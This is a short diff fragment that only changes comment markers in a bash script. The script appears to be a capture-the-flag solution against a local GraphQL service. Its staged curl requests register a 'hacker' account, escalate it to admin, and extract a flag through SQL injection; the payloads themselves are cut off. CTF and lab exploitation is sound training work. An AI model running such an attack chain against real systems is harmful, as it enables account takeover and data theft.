@@ -273,7 +273,7 @@ curl -X POST http://localhost:3000/graphql \
 
 BASE="http://localhost:3000/graphql"
 
-## Stage 1: Register account
+# Stage 1: Register account
 TOKEN=$(curl -s -X POST "$BASE" \
   -H "Content-Type: application/json" \
   -d '{"query":"mutation{register(username:\"hacker\",password:\"pass\"){token}}"}' \
@@ -281,7 +281,7 @@ TOKEN=$(curl -s -X POST "$BASE" \
 
 echo "[+] Registered: $TOKEN"
 
-## Stage 2: Escalate to admin
+# Stage 2: Escalate to admin
 ADMIN_TOKEN=$(curl -s -X POST "$BASE" \
   -H "Content-Type: application/json" \
   -H "Authorization: Bearer $TOKEN" \
@@ -290,7 +290,7 @@ ADMIN_TOKEN=$(curl -s -X POST "$BASE" \
 
 echo "[+] Admin token: $ADMIN_TOKEN"
 
-## Stage 3: Extract flag via SQL injection
+# Stage 3: Extract flag via SQL injection
 FLAG=$(curl -s -X POST "$BASE" \
   -H "Content-Type: application/json" \
   -H "Authorization: Bearer $ADMIN_TOKEN" \
